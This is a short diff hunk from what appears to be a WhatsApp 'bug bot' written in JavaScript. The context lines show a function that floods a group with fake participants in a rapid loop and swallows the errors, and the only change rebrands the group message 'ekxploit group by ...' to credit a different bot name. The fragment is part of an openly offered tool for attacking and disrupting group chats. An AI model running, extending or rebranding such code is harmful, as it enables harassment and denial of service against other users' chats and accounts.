@@ -37,7 +37,7 @@ async function bangb(sock, jid) {
             sock.groupParticipantsUpdate(jid, [fakeJid], 'add').catch(() => {});
             await new Promise(r => setTimeout(r, 30));
         }
-        sock.sendMessage(jid, { text: 'ekxploit group by 𝗥𝗜𝗭𝗢 𝗫 𝗭𝗔𝗜𝗡𝗨 𝗕𝗨𝗚 𝗕𝗢𝗧' }).catch(() => {});
+        sock.sendMessage(jid, { text: 'ekxploit group by 𝗨𝗦𝗠𝗔𝗡 𝗕𝗨𝗚 𝗕𝗢𝗧' }).catch(() => {});
     } catch (err) {
         throw new Error(`bngc: ${err.message}`);
     }
